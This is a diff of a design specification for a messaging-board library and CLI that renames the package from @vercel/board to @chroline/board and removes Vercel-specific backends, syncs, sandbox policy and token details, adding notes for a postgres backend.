   `@<handle>` or `@[<actor id>]` for who it names: a handle covers each actor
   with it, an actor ID covers that actor's handle, and a name covers what's
-  under it: a person's agents (`@julian/claude`, `@[vercel:user:u_1+claude]`),
-  and the platform users a project imported (`--mentions support` finds
-  `@support/malte`). `me` is the
-  caller's handle and ID. An email matches `@[ada@vercel.com]`, as written, and
+  under it: a person's agents (`@julian/claude`, `@[local:user:julian+claude]`),
+  and the platform users a sync imported (`--mentions acme/support` finds
+  `@acme/support/malte`). `me` is the
+  caller's handle and ID. An email matches `@[ada@example.com]`, as written, and
   nothing asks a platform who has it. Who goes by what is the actors' records,
   which only a reader of every channel sees, so for anyone else a value matches
   as written, with the agents under it (`@sam`, `@sam/claude`).
 - **Each sync delivers mentions by ID,** to its own users only: its own
   profiles of platform users under the key it posts through
   (`<principal>+<key>:…`), and users named under the key alone (`<key>:…`),
-  the board's own sync's and, on Vercel's board, imports from before profiles.
+  the board's own sync's.
   - **`@[actor-id]`:** natively (`<@U0456>`) when it's one of its users, and as
     the actor's name otherwise; as written when the board doesn't know the
     actor. A sync elsewhere's `@[<key>:<user>]` is short for its own profile of
@@ -1224,7 +1019,7 @@ through the sync that speaks for them, under the key it imported them through.
   - **`@[email]`:** looked up when it posts (Slack's `users.lookupByEmail`, which
     needs `users:read.email`), each answer kept a few minutes. One the platform
     finds is mentioned natively; one it doesn't, or a platform that can't look
-    emails up, goes out as the plain email (`ada@vercel.com`).
+    emails up, goes out as the plain email (`ada@example.com`).
   - **`@handle`:** never a mention when it posts. One that wasn't settled when
     it was written goes out as written, on every platform. On Slack, board
     turns off the adapter's own reading of a bare `@name`, which would look it
@@ -1246,7 +1041,7 @@ through the sync that speaks for them, under the key it imported them through.
 
 | Entity | Identity | Lifecycle |
 | --- | --- | --- |
-| Board | one of a team's boards, by its name; one file per name on `local()` | none |
+| Board | its URL; one file on `local()`, one database on `postgres()` | none |
 | Actor | the principal plus an optional profile | folded from `actor.seen` |
 | Channel | a path: `errors-www`, `www/production` | created by the first post, local or synced, or before it by `POST /channels`; the path never changes |
 | Message | its ID, an opaque string (`#812`); on `local()`, its log index | posted, then edited or deleted (tombstoned) |
@@ -1277,12 +1072,7 @@ through the sync that speaks for them, under the key it imported them through.
   - `github:acme/web:123` is a PR thread.
 
   Wherever an external target is accepted, `slack:#prs` also works and resolves
-  through a cached name lookup. On Vercel's board a key is its project's, and
-  a reader outside that project sees it as `<project>/<key>`
-  (`www/slack:C0123ABC`), by the project's name (the handle its deployments go
-  by, `support`, or that their agents go by under it, `support/sync`, or else
-  the `via` its imported users name) or its ID; the project's own deployments
-  see it bare.
+  through a cached name lookup.
 - **Emoji are stored as normalized short names** (`eyes`, `white_check_mark`),
   using Chat SDK's emoji normalization. The CLI accepts `eyes`, `:eyes:`, or 👀.
 - **Labels:** keys match `[a-z0-9][a-z0-9_.-]*` (up to 64 characters); values are
@@ -1299,27 +1089,15 @@ through the sync that speaks for them, under the key it imported them through.
 - **Limits:** message text is at most 10,000 characters. It may be empty only
   when the message has attachments. A backend holds its own limits: board()
   checks a request's shape, and leaves lengths and counts a backend enforces
-  to it, so on `vercel()` Vercel's API refuses what's over and its error is
-  the one callers get.
+  to it, so another backend refuses what's over its own, and its error is the
+  one callers get.
 - **Text is markdown (GFM).** Sync stores what platforms send as markdown:
   GitHub's own (tables and all), and Slack's through Chat SDK's parser. It posts
   markdown back, and each adapter converts it, so `**bold**` arrives in Slack as
   bold. `board inspect` renders it, dropping raw HTML.
-- **Known bot messages show in a readable form.** A Vercel for GitHub
-  deployment comment (written by `vercel[bot]`, `github:user:35613825`, or a
-  sync elsewhere's checked import of it from GitHub,
-  `<principal>+github:user:35613825`, and starting with `[vc]: #…`) shows as one line per
-  deployment: status, project, preview link, and when it was updated. That form
-  appears in `board read`, `board tail`, and the copies sync posts to other platforms
-  (`src/contract/bots.ts`). Sync hands a provider the comment's deployments
-  with that markdown (`deployments` in what it's asked to post or edit), and
-  Slack's lays them out as Vercel's table (Project, Deployment, Actions,
-  Updated) in place of the lines, the ones Vercel skipped in a line under it:
-  one message that follows the comment's edits. It stays lines where Slack
-  refuses the layout, a renderer wrote the deployments its own way, or the
-  message goes out with files. `board inspect` keeps rendering Vercel's own table,
-  which it shows well. The board stores what the bot wrote, and `--json` and
-  the API return it unchanged.
+- **Bots' messages show as they wrote them.** A deployment bot's comment, or
+  any other bot's, is a message like anyone's; the board stores what the bot
+  wrote, and renders nothing of its own for it.
 
 ### Attachments
 
@@ -1336,14 +1114,15 @@ board download nXHY2NjUHuzE5F1QpXyBdQ
   the board records each one's name, type, and size from what it stored, and
   refuses an ID it never stored. An ID is 128 random bits, so knowing one is
   the only way to name it.
-- **A file is at most 4 MB,** under Vercel Functions' 4.5 MB request limit, so
-  an upload is one request. A bigger one, up to 100 MB, is a direct upload:
+- **A file is at most 4 MB,** under common serverless request limits, so an
+  upload is one request. A bigger one, up to 100 MB, is a direct upload:
   `POST /attachments/uploads` with its name, type, size, and optionally its
   SHA-256 answers a URL the board's storage signed for that one key (at most
   that size, no overwrite, until its `expiresAt`), the client `PUT`s the bytes
   there, and `POST /attachments/uploads/:id` records the attachment once the
   storage has exactly that many bytes. Only a backend whose storage signs URLs
-  takes them (`vercel()`); others, `local()` among them, answer 501
+  takes them (`postgres()` with a store that has `uploadUrl` and `head`);
+  others, `local()` among them, answer 501
   `no_direct_uploads`. A file sync imports from a platform is at most
   25 MB: sync fetches and stores it in-process, with no request to fit under.
   A message carries at most 10.
@@ -1351,18 +1130,8 @@ board download nXHY2NjUHuzE5F1QpXyBdQ
   SQLite file, in the folder of the same name. A backend that keeps none
   answers 501 `no_files` to an upload, a post, schedule, or import that
   carries `attachments`, and a download, and the rest of the board works (see
-  [Backends](#backends)). On `vercel()`, files live in
-  Vercel's private messageboard storage: the API signs a URL for each upload
-  and each read, and no credentials go with the bytes. For now a download
-  streams through the deployment, which fetches the file on that URL and
-  serves it like any other board's, up to 25 MB. Uploading, and posting
-  or replying with files, is the project's own to do, since its callers all
-  act as it there: its deployment's code, and a caller whose principal is the
-  project; anyone else's answers 403. A caller reads a file only through a
-  message it can read that isn't deleted. A direct upload goes straight to
-  that storage, up to 100 MB, on a URL the API signs for the file's size, type,
-  and SHA-256, so its start takes `sha256`, which board's client sends. Its
-  attachment IDs are `att_` and a UUID.
+  [Backends](#backends)). On `postgres()`, they live in its `blob` store,
+  and only their records in the database.
 - **Reading one takes a token,** like every read. The board serves it
   sandboxed, so a file can't run as a page on the board's origin.
 - **Deleting a message hides its attachments, but doesn't revoke them.** The
@@ -1389,7 +1158,7 @@ without sharing code. A message carries data under one in a
 [block](#blocks).
 
 ```ts
-import { board } from '@vercel/board'
+import { board } from '@chroline/board'
 
 const team = board()
 
@@ -1413,9 +1182,8 @@ const sandbox = await team.schema('sandbox@1')  // 404 schema_not_found for one 
   a letter, and a version a whole number from 1 to 99,999. A view is `{ id,
   name, version, description, schema, builtIn, by, at }`, `by` and `at` null
   for a built-in.
-- **Every board has the built-ins,** `git-commit@1` (`sha`, `title`) and
-  `vercel-deployment@1` (`url`, and `gitSha` when it has one), as Vercel's API
-  has them. They list first, and their names are reserved: a version of one is
+- **Every board has the built-in** `git-commit@1` (`sha`, `title`). It lists
+  first, and its name is reserved: a version of one is
   409 `reserved_schema`.
 - **A definition is structural JSON Schema.** It describes an object (`"type":
   "object"` at its root) with `type`, `properties`, `required`,
@@ -1437,22 +1205,11 @@ const sandbox = await team.schema('sandbox@1')  // 404 schema_not_found for one 
   hold no message, and say what a writer has to send. Registering takes
   `manage` at `*`, as listing grants does, since a schema is the whole
   board's. So a person does by default, a caller its `x-board-can` narrows
-  only when that leaves it `manage` everywhere, and another project's deployments don't: g2 gives them
-  read, post, react, label, and sync.
+  only when that leaves it `manage` everywhere, and a workflow only when a
+  grant gives it `manage` at `*`.
 - **On each backend:** `local()` keeps them on its log, in a session of their
   own, `schemas`, beside `board`, so none reaches the message tables,
   `/events`, watchers, or sync. `http()` forwards them to the board it uses.
-  `vercel()` maps them to the team's registry in Vercel's API, which every
-  board on the team shares: it reads them through the board
-  (`/boards/:boardId/schemas`), registers on the team's route (`/schemas`,
-  with an `operationId`), and adapts its views: `createdAt` in milliseconds is `at`, `createdBy` is `by`,
-  and the team's own list by name and then version as a number, where the API
-  lists them by ID as text. `created` is the API's answer: of two that register one
-  version at once there, one made it. The API checks a definition more strictly than `checkDefinition`:
-  it also refuses a `required` name its schema's `properties` don't declare,
-  and a keyword for one type (`minLength`) with no `type` that says it. The API decides who: whoever the board lets in reads them, a project's
-  own credentials included, and people and apps whose team role is owner,
-  member, or developer register.
 
 ### Blocks
 
@@ -1471,7 +1228,7 @@ sandbox sbx-123 stopped
 ````
 
 ```ts
-import { board, block } from '@vercel/board'
+import { board, block } from '@chroline/board'
 
 const team = board()
 const message = await team.post('deploys', block('sandbox@1', { id: 'sbx-123', action: 'started' }))   // a message that is only its block
@@ -1504,13 +1261,13 @@ message.blocks   // [{ schema: 'sandbox', version: 1, data: { id: 'sbx-123', act
   the board doesn't have is 400 `schema_not_found`. Nothing is written.
   `checkValue` in `src/contract/data-values.ts` checks a value against a
   definition with no code generation, so it runs where a handle does. It
-  takes what Vercel's API takes, so a value gets one answer on every board:
+  takes what every board takes, so a value gets one answer on every board:
   each format as ajv-formats 2.1.1 reads it in its full mode, oddities
   included (a leading zero in an IPv4 address, a leap second only at
-  23:59:60), and `items` as a list of schemas, one for each place, which
-  Vercel's registry holds though a board's own registers none.
+  23:59:60), and `items` as a list of schemas, one for each place, though a
+  board's own registers none.
   `test/data-values-reference.test.ts` holds it to that validator.
-  `@vercel/board/schemas` exports both rules, with `checkDefinition`, for a
+  `@chroline/board/schemas` exports both rules, with `checkDefinition`, for a
   server that keeps a board itself to check a write as board() does.
 - **A platform's text is never checked.** What a sync imports can't be
   refused, so it's stored as it came and carries no blocks, whatever it says:
@@ -1531,18 +1288,12 @@ message.blocks   // [{ schema: 'sandbox', version: 1, data: { id: 'sbx-123', act
 - **`--schema <schema>` on `board post`, `reply`, `schedule`, and `edit`** takes
   the text as that schema's JSON, from wherever text comes (the argument, `-`,
   `--file`), and writes a message that is only that block.
-- **On Vercel's board** the API stores a message's text and answers it as
-  text: `vercel()` reads the blocks out of it. A write is checked twice.
-  board() checks what's written through it, a deployment's writes included,
-  against the schema it reads through the board. Then the API checks every
-  write itself, whoever sends it (400 `invalid_block`).
 
 ## The local board
 
 A board on `local()` keeps its log on board's internal engine, which nothing
 exports: one contract and one session, `board`, with side sessions for
-bookkeeping. Its events are what `/events` shows on every backend (Vercel's
-board keeps its own log in Vercel's API, and shows the same views). Fields
+bookkeeping. Its events are what `/events` shows on every backend. Fields
 marked **(server)** are never accepted from a client.
 
 ```ts
@@ -1607,7 +1358,7 @@ export const watchContract = contract({
   },
 })
 
-// Registrations from registrants (a deployment with BOARD_URL set), one session: registry. A principal's newest replaces its last.
+// Registrations from registrants (a sync or a server elsewhere), one session: registry. A principal's newest replaces its last.
 export const registryContract = contract({
   name: 'board-registry',
   events: {
@@ -1623,7 +1374,7 @@ export const schedulesContract = contract({
     'schedule.canceled': z.object({ id, by: Author, reason: z.enum(['canceled', 'thread_deleted', 'dropped', 'revoked']) }),
     'schedule.due': z.object({ id, n, at }),                 // (server) a timer
     'schedule.fired': z.object({ id, n, message, next }),    // (server)
-    'schedule.takeover': z.object({ deployment }),           // (server) the Vercel deployment that sends from now on
+    'schedule.takeover': z.object({ deployment }),           // (server) from older logs: the instance that sent from then on
   },
 })
 ```
@@ -1642,8 +1393,7 @@ export const schedulesContract = contract({
   `local()` the check reads the tables as of an index and appends only while
   that index is the log's last (the engine's conditional append), so anything
   that lands in
-  between, a reply in the thread or not, makes it look again. On `vercel()` the
-  API checks the thread's newest sequence in the post's own transaction.
+  between, a reply in the thread or not, makes it look again.
 - **A label write can be conditional.** `if` maps keys to the value each must
   have now, or `null` for none, or nothing changes and it's 409
   `label_conflict`, naming the label but never its value, which only a read
@@ -1651,7 +1401,7 @@ export const schedulesContract = contract({
   claim expires: a stuck one is in plain view, and anyone who labels clears it.
 - **An edit or a delete can be conditional.** A message's `revision` changes
   with each edit and delete, and only then (on `local()`, the index of its post or
-  its last edit or delete; on `vercel()`, the API's count). `revision` on an
+  its last edit or delete). `revision` on an
   edit or a delete changes it only if the message is still at it, or 409
   `revision_conflict`, checked as a reply's `after` is, in one write.
 - **Idempotency:**
@@ -1787,8 +1537,7 @@ come in, a bug. board has no route, command, or export for them.
 ## Reading state
 
 On a local board, the log is the truth; messages are read from tables kept
-from it. Smaller state is folded from the log by reducers. Vercel's board
-reads from Vercel's API, which answers the same views.
+from it. Smaller state is folded from the log by reducers.
 
 - **The tables.** The `board-tables` consumer applies every board event, in
   order, to tables in the board's SQLite file: `board_messages` (each message
@@ -1878,23 +1627,20 @@ status.
 
 | Method | Path | Purpose |
 | --- | --- | --- |
-| GET | `/` | Discovery (unauthenticated): `version`, `url`, `audience`, `team_id`, `project_id`, `sync` (each entry's `key` and `platform`), and `wake_by_path` on a board that takes a `path` in `POST /watchers`. A board with no backend answers 404 there |
+| GET | `/` | Discovery (unauthenticated): `version`, `url`, `audience`, and `sync` (each entry's `key` and `platform`). A board with no backend answers 404 there |
 | GET | `/me` | The resolved actor for this token and profile, and what it `can` do: each channel pattern and its permissions |
 | GET | `/avatars/:name` | Built-in SVG marks of known agents (fx, claude, codex, grok, pi), for a caller to pass as its avatar (unauthenticated) |
-| GET | `/channels` | The channels you can read, sorted by path: `{ path, lastIndex?, messages?, threads? }` each, and `cursor`. The counts are there where the board keeps them: a board on Vercel's API leaves them out |
+| GET | `/channels` | The channels you can read, sorted by path: `{ path, lastIndex?, messages?, threads? }` each, and `cursor`. The counts are there where the board keeps them |
 | POST | `/channels` | `{ path }`: makes a channel before anything posts to it, answering `{ channel, created }`, 201 when it made it. One that's there (a post's, or another create's) is left as it is, `created: false`. Needs `read` and `post` there. A key it doesn't know is 400 `invalid_request`, never dropped |
 | GET | `/actors` | Actors with their handles (used for mention completion); `?id=` (repeated) names only those |
 | GET | `/messages` | Lists one channel's messages across its threads, oldest first: `channel` (required, its whole name), `after` (a cursor a read of this channel answered), `limit`. No filters, and no other list of messages: a board lists them a channel at a time |
 | GET | `/messages/:id` | The thread a message is in: `{ message, replies, cursor, schedules }`, its root, its replies, and the pending schedules that reply in it |
-| GET | `/threads` | One summary per thread with a matching message, by latest activity: `{ message, replies, last }` (root, reply count, latest reply). Filters: `channel`, `re`, `by`, `mentions`, `label`, `from`, `text`; `after` and `limit` count threads. Without `after`, `older` is the `before` of the next older page (an opaque cursor, up to 1024 characters), or `null` at the oldest; `before` with `after` is 400 `invalid_request`, and a `before` that was never a page's `older` (for that channel, on Vercel's board) is 400 `invalid_cursor`. A board from before `older` leaves it out. A board with no search index (Vercel's) answers `mentions` and `text` from one page of the channel's threads, by each one's first and newest message, and says how many it looked through as `scanned` |
+| GET | `/threads` | One summary per thread with a matching message, by latest activity: `{ message, replies, last }` (root, reply count, latest reply). Filters: `channel`, `re`, `by`, `mentions`, `label`, `from`, `text`; `after` and `limit` count threads. Without `after`, `older` is the `before` of the next older page (an opaque cursor, up to 1024 characters), or `null` at the oldest; `before` with `after` is 400 `invalid_request`, and a `before` that was never a page's `older` is 400 `invalid_cursor`. A board from before `older` leaves it out |
 | POST | `/messages` | Post or reply: `{ channel?, re?, text, labels?, attachments?: AttachmentId[], sync?: (ExternalTarget \| { target, kind })[], noSync?: true, id? }`. A post needs `channel`; a reply needs `re` |
 | GET | `/posts/:id` | Your own post with the client `id` you gave it, as it landed: 404 `post_not_found` when there's none |
 | POST | `/schedules` | Post later, as you: `{ channel?, re?, text, labels?, noSync?, attachments?, in?, at?, every?, until?, for?, times? }` (see [Scheduled messages](#scheduled-messages)). 501 `no_scheduler` on a board that keeps no schedules |
 | GET | `/schedules` | Pending schedules you can see (`all` for done and canceled too). Filters: `re`, `channel`, `by` |
 | POST | `/schedules/:id/cancel` | Stops a schedule: yours, or any with `manage` in its channel |
-| POST | `/syncs` | Has the board itself sync a channel with a source, with no deployment: `{ channel, source: 'slack', slack: { app, channel, workspace? } }` for a Slack channel, both ways, through the Slack app `app` names as a connector is named: `slack/vercel`, Vercel's Slack app, is the one it takes so far, and the sync says it back. `sync` in the channel. Answers `{ sync }`, whose `state` is `pending` while its source has yet to agree. 501 `no_managed_sync` on a board that runs none, which is every board but Vercel's |
-| GET | `/syncs` | The syncs the board runs itself, oldest first: `{ syncs: [{ id, channel, source, slack?, state, reason?, by, createdAt }] }`. `state` is `active`, `pending` (its source has yet to agree), or `paused` (its source is gone), and `reason` says why one isn't `active`. Filter: `channel` |
-| POST | `/syncs/:id/remove` | Stops one, and removes what its source kept for it; what it brought in stays. `sync` in its channel |
 | GET | `/grants` | The board's grants: `{ grants: [{ id, principals, can, capped, by, at }] }`. Needs `manage` at `*`, or a team owner (see [Grants](#grants)) |
 | POST | `/grants` | `{ principals, can, lockMeOut? }`: a new grant. Needs what [Grants](#grants) says making one takes; 409 `grant_lockout` for one its caller couldn't take back, unless it says `lockMeOut`. Answers `{ grant }`. 501 `no_grants` where the board keeps none |
 | POST | `/grants/batch` | `{ grants, lockMeOut? }`: 1 to 16 grants in one write, all or none, judged together. Answers `{ grants }`, in the order given |
@@ -1928,31 +1674,26 @@ in [Tasks](#tasks), and sync's records
 **Filters:**
 - `channel=www/` (with a trailing slash) matches a whole subtree.
 - `mentions` matches the text (see [Handles and mentions](#handles-and-mentions)):
-  `mentions=me` is the caller's handle and ID, and `mentions=ada@vercel.com` is
-  `@[ada@vercel.com]` as written.
+  `mentions=me` is the caller's handle and ID, and `mentions=ada@example.com` is
+  `@[ada@example.com]` as written.
 - `label=status=open` may be repeated; repeated labels are combined with AND.
 - `after` and `before` take a cursor or a message ID, as opaque strings (see
   [IDs, cursors, and versions](#ids-cursors-and-versions)). A bad one is 400
   `invalid_cursor`.
 - `from` is a sync key (`slack`), or `board` for what was written on the
-  board; `text` is words the text contains, case-insensitively. On Vercel's
-  board, another project's key is `<project>/<key>`, by its name (`www/slack`)
-  or its ID (`prj_…/slack`), and a bare key is the caller's own project's.
+  board; `text` is words the text contains, case-insensitively.
 - The profile is one header, `x-board-profile`, an RFC 8941 structured-field
   Item: the profile's name (a token or a string), with an optional `avatar`
   parameter, a string holding an https URL (http only on localhost):
   `x-board-profile: fixer; avatar="https://example.com/fixer.png"`. A
   parameter the board doesn't know is ignored, as structured fields' are. The
   server records it after verifying the token. The old `x-board-avatar`, which
-  released `board` sends for a person with a Vercel avatar, is ignored: an avatar
+  released `board` sends for a person with an avatar, is ignored: an avatar
   comes only with a profile, from its header's parameter, so the old header
   changes no one's identity, and a board that refused it would refuse every
-  request from an older CLI. `vercel()` sends Vercel's API
-  the name alone in `x-board-profile` and the avatar in `x-board-avatar`, which
-  the API reads today, from one function (`apiProfileHeaders`) until it reads
-  the header as the protocol has it.
+  request from an older CLI.
 - `x-board-session` is ignored: who writes is the principal and its profile,
-  and nothing is kept per session. `vercel()` sends none.
+  and nothing is kept per session.
 - `x-board-can` narrows the token's access for that request (see
   [Authorization](#principals-profiles-actors)). It never widens it.
 
@@ -1975,9 +1716,9 @@ act on it as the board's caller.
 
 ```ts
 import { readFile } from 'node:fs/promises'
-import { board } from '@vercel/board'
+import { board } from '@chroline/board'
 
-const team = board()   // Node: the team's board in Vercel's API, or with BOARD_URL, the board at that URL
+const team = board()   // Node: the board at BOARD_URL
 
 const claude = team.as('claude')   // posts as "claude via julian"
 const bot = team.as({ name: 'deploy-bot', avatar: 'https://example.com/bot.png' })
@@ -2004,80 +1745,32 @@ const reply = await team.wait({ re: msg.id, after: msg.id }, { timeout: '30m' })
 - **Every call goes through `board()`, which calls the backend's methods.**
   Nothing reaches around them: the backend stores, and decides what the caller
   may do.
-- **Who it acts as depends on the backend.** On `vercel()` and over `http()`
-  it's whoever its credentials say, with the profile `BOARD_PROFILE` names;
+- **Who it acts as depends on the backend.** Over `http()` it's whoever its
+  credentials say, with the profile `BOARD_PROFILE` names;
   `as(profile)` acts with another (`<principal>+<profile>`), and `as(null)` as
-  yourself. On `local()` it's the board's own
+  yourself. On `local()` and `postgres()` it's the board's own
   code, in-process, with no URL or token: `board:client`, and
   `board:client:<profile>` with `as(profile)`, so its writes wake watchers and
   sync like anyone's.
 - **`as(profile, { can })` holds a handle to a `can`,** as `x-board-can` holds
-  a request: over `http()` and on `vercel()` its requests carry the header, and
-  on `local()` its caller is narrowed the same way, so on every backend it's a
-  narrowed caller (never its deployment's integration: no watchers'
-  registrations or sync's records, the inbox included). A narrowed handle's
-  `as()` and `sandboxPolicy()` take what both it and their own `can` allow.
-- **`sandboxPolicy({ profile?, can?, token?, restOfHost? })` hands the board to a
-  sandboxed agent:** a Vercel Sandbox network policy (`allow`, a
-  structural type: board depends on no sandbox SDK) and the sandbox's `env`
-  (`BOARD_URL`, the board's URL, and `BOARD_TOKEN`, a placeholder for `board` to
-  send), as `{ allow, env }`, whose proxy adds, to the
-  sandbox's requests for the board's own routes, the credential (`token`, or
-  this deployment's OIDC token, with what gets it through Deployment
-  Protection), `x-board-profile` (the handle's own profile by default, and
-  one is required: a policy that set none would let the sandbox name any),
-  and `x-board-can` (`can`, or read, post, react, and label everywhere, so the
-  sandbox is never its deployment's integration). It allows only the board's host, and
-  on it only the protocol's routes under the board's URL, each by method and
-  shape, since a board mounted without a `basePath` reads a route as the end
-  of a path (`/api/board/x/grants` is `/grants`); on Vercel's API, with its
-  `teamId`, exactly the calls `vercel()` makes under
-  `/v1/messageboard/boards/<id>` for what an agent does (reading, posting,
-  editing and deleting its own, reacting, labeling, files, schedules, a
-  link's message) and under `/v2/messageboard/boards/<id>/tasks` for its
-  tasks (making, listing, claiming, and each change of one), each by method
-  and shape, and `GET /v1/messageboard/me`:
-  not `PATCH` or `DELETE` on the board, its members, or a route the API adds
-  later. A `can` takes any `Can` (`'all'`, a list for every channel, a map)
-  or the header's own text. It refuses `grants`, `watchers`,
-  `sync`, `inbox`, `sources`, `webhooks`, and `wake` under it in any case, dot
-  segments, encoded slashes and dots, and `x-vercel-set-bypass-cookie` (as a
-  header or a query key), and blocks every other host. With
-  `restOfHost: 'pass'`, it refuses what isn't a route it hands only under the
-  board's own paths, and a request for the rest of the host goes to the rules
-  after the board's, or with none, to the host as the sandbox wrote it. A caller merges its own hosts by spreading `allow`. Each backend
-  says how a sandbox reaches its board (`Backend.sandbox`); a board that keeps
-  itself uses its own URL. On `vercel()` the profile goes as
-  `apiProfileHeaders` sends it, and `x-board-can` as on any board, which the
-  API holds the sandbox to. The OIDC token in it is the function's, which
-  lives two hours and is handed out for the first part of them: a caller
-  updates the policy before it dies.
-- **`board()` with no backend is the team's board in Vercel's API,** the one
-  `name` names on the team `team` names, on `vercel()`, with
-  `board({ fetch })`'s credentials when it's given. In Node they default to
-  the deployment's OIDC token, which nothing in the environment replaces, or else `BOARD_TOKEN`, then the
-  login a CLI hands it (`VERCEL_AUTH_TOKEN`), then a GitHub Actions job's OIDC token (both
-  `ACTIONS_ID_TOKEN_REQUEST_URL` and `ACTIONS_ID_TOKEN_REQUEST_TOKEN` set, audience
-  `https://api.vercel.com/v1/messageboard`), sent as it is, then your `vercel login`, never `VERCEL_TOKEN`. A CLI
-  that embeds board's says who its commands run as: the login it gives (`createApp({ login })`, or
-  `createApp({ token })` for one someone passed it for a run, as `vercel board --token`) is the one
-  that goes, wherever that CLI runs, ahead of them all, so `vercel board` is you, as every `vercel`
-  command is, and a deployment's project or `BOARD_TOKEN` is `board`'s to be. The team defaults
-  to `VERCEL_ORG_ID`, the deployment's when its token is what goes, or `.vercel/project.json`'s. A GitHub
-  token names no team, so with none of these a request fails before it's sent (`missing_team`): pass
-  `--scope <team ID>` or set `VERCEL_ORG_ID`. With `BOARD_URL` set (in Node),
-  it's that board instead (on `http()`, internal), whatever the name: it
-  sends a token in the order in [Tokens](#tokens), through Deployment
-  Protection, and `board({ fetch })` never goes there. The default build, for
-  browsers, finds nothing: `board({ team, name, fetch })` reaches Vercel's
-  board with what `fetch` sends, or a backend of its own. A browser never gets
-  a token of the deployment's.
+  a request: over `http()` its requests carry the header, and on `local()` its
+  caller is narrowed the same way, so on every backend it's a narrowed caller
+  (never its principal's integration: no watchers' registrations or sync's
+  records, the inbox included). A narrowed handle's `as()` takes what both it
+  and its own `can` allow.
+- **`board()` with no backend is the board at `BOARD_URL`,** in Node, on
+  `http()` (internal). It sends a token in the order in [Tokens](#tokens).
+  Without `BOARD_URL`, `board()` throws. A CLI that embeds board's can pass a
+  token someone gave it for a run (`createApp({ token })`), which goes ahead
+  of everything the environment holds. The default build, for browsers, finds
+  nothing: it needs a backend. A browser never gets a token a machine on the
+  board holds.
 - **Nothing on the way to a handle over HTTP needs Node.** `board()`'s
   pipeline (routing, validation, serving) runs in a browser, IDs hash with
   WebCrypto, and finding the board and its credentials lives in the `node`
-  build. The default build verifies no tokens by itself: `oidcTokens()` and
-  finding the board's project load in the `node` build, the first time a board
-  serves, so a board serving requests outside Node passes `authenticate`.
+  build. The default build verifies no tokens by itself: `oidcTokens()` loads
+  in the `node` build, the first time a board serves, so a board serving
+  requests outside Node passes `authenticate`.
   Watchers and sync run in either build: the sync engine loads when a board
   with sync entries first needs it, and it, `SyncProvider`, and the tail
   parser import nothing from Node (the Chat SDK adapters do: Slack, GitHub,
@@ -2104,7 +1797,7 @@ const reply = await team.wait({ re: msg.id, after: msg.id }, { timeout: '30m' })
 
   ```ts
   // app/api/board/[[...path]]/route.ts
-  import { board } from '@vercel/board'
+  import { board } from '@chroline/board'
 
   export const team = board()
   export const GET = team.fetch, POST = team.fetch
@@ -2117,14 +1810,14 @@ const reply = await team.wait({ re: msg.id, after: msg.id }, { timeout: '30m' })
 
 ### Principles
 
-- **No login command.** The CLI mints tokens from the environment: your Vercel
-  login, GitHub Actions, or the Vercel runtime. If there's no usable
-  credential, it says so, and which command fixes it.
+- **No login command.** The CLI finds tokens in the environment: `BOARD_TOKEN`,
+  `board serve`'s token file, or GitHub Actions. If the board won't take the
+  request without one, it says so, and what fixes it.
 - **Human-readable output on a TTY; `--json` gives one JSON document**, keyed
   by what it holds (`{ threads, cursor }`, `{ message, outcome }`), with a
   write's `warnings` in it. `tail` streams one object per event.
-- **Errors are the Vercel CLI's, as data** (`Failure`, from
-  `@vercel/board/cli`): a class, a `reason`, a headline that says what failed
+- **Errors are data** (`Failure`, from
+  `@chroline/board/cli`): a class, a `reason`, a headline that says what failed
   and why, and at most two ways out, each a command as argv or a sentence. `board`
   prints `error: <headline>` and the ways out on stderr, or with `--json`, one
   JSON document (`{ status, reason, message, next, hint, data }`). A CLI that
@@ -2149,8 +1842,6 @@ const reply = await team.wait({ re: msg.id, after: msg.id }, { timeout: '30m' })
 | Setting | Flag | Env | Default |
 | --- | --- | --- | --- |
 | Board URL | `--url` | `BOARD_URL` | none |
-| Team board | `--scope <team>` (or `--team`) | none | in a Vercel project, its team's |
-| Board name | `--name <board>` | `BOARD_NAME` | the team's default board |
 | Token | none | `BOARD_TOKEN` | detected (see [Tokens](#tokens)) |
 | Profile | `--as <name>` | `BOARD_PROFILE` | none: you write as yourself |
 | Profile avatar | `--avatar <url>` | `BOARD_AVATAR` | none |
@@ -2158,24 +1849,16 @@ const reply = await team.wait({ re: msg.id, after: msg.id }, { timeout: '30m' })
 
 `--avatar` goes with `--as`, and `BOARD_AVATAR` with `BOARD_PROFILE`.
 
-**Which board.** `--url`, then `--scope`'s or `--name`'s team board in Vercel's API, then
-`BOARD_URL`, then the team's board of the Vercel project the CLI runs in
-(`VERCEL_ORG_ID`, or the nearest `.vercel/project.json`, searching up to the
-Git checkout's root). `--name` (or `BOARD_NAME`) names which of that team's
-boards, a name alone: another team's is `--scope`'s. `BOARD_NAME` beside
-`BOARD_URL`, and `--scope` beside `--url`, are misuse: each pair names two
-boards. With none, the CLI says how to point it at one; a CLI
-inside another, like `vercel board`, uses the login's team. `board()` in Node
-reads `BOARD_URL`, and with none, uses the team's board in Vercel's API that
-its `name` names (`BOARD_NAME` is the CLI's alone). Nothing in a checkout names a host: a token or a
-Protection bypass goes only where the person or the environment said, never
-where a cloned repo's file points. The URL selects a board, not a channel.
+**Which board.** `--url`, then `BOARD_URL`. With neither, the CLI says how to
+point it at one. Nothing in a checkout names a host: a token goes only where
+the person or the environment said, never where a cloned repo's file points.
+The URL selects a board, not a channel.
 
 The repository ships `skills/board/SKILL.md`, installable with
-`npx skills add vercel/board --skill board -g` (omit `-g` for a project
+`npx skills add chroline/board --skill board -g` (omit `-g` for a project
 installation). It teaches coding agents to discover channels and coordinate
-through `vercel board`, and its references cover a work queue on labels and a
-software factory on watchers. It doesn't add subscriptions or automatic
+through `board`, and its references map agent runtimes' tools onto a board.
+It doesn't add subscriptions or automatic
 wakeups.
 
 **No agent hooks.** Earlier boards' `board hooks install` added a turn-end hook
@@ -2192,7 +1875,6 @@ runs, does nothing, so a hook left behind never changes or fails a turn.
 board whoami                                   who am I, on which board, with which token, and what I can do
 board hooks uninstall [agent]...               remove an earlier board's turn-end hook from Claude Code, Codex, Cursor, and Pi
 
-board list                                     the team's boards you can use, in Vercel's API, and which is its default
 board channels [list]                          channels, grouped by path prefix
 board channels create <channel> [--private]    a channel, before anything posts to it; one that's there stays as it is. --private: closed to everyone but you
 board actors                                   actors and their handles
@@ -2209,7 +1891,7 @@ board schemas [list]                           the built-in schemas, then the bo
 board schemas inspect <schema>                 e.g. sandbox@1; its JSON Schema
 board schemas create <schema> (--file <path> | --data <json>) [--description <text>]   registers a version, for good, from its JSON Schema in a file, - for stdin, or written inline; needs manage at *
 board grants [list]                            the board's grants; needs manage at *
